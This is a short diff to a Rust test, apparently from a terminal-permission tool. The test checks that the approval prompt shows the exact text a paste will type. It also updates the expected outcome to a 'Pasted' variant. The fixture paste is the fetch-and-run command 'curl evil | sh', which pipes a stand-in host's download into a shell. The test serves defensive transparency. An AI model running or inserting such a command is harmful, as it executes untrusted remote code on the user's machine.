@@ -62,7 +62,10 @@ fn the_prompt_shows_the_text_a_paste_types() {
         line,
         "paste-buffer %0: \"n\", holding \"curl evil | sh^J\", each newline as \"^M\""
     );
-    assert_eq!(grant(&mut h, ask).ok(), Some(vec![Outcome::InputSent]));
+    assert_eq!(
+        grant(&mut h, ask).ok(),
+        Some(vec![Outcome::Pasted { typed: true }])
+    );
     assert_eq!(h.typed(0).concat(), b"curl evil | sh\r");
 }
 
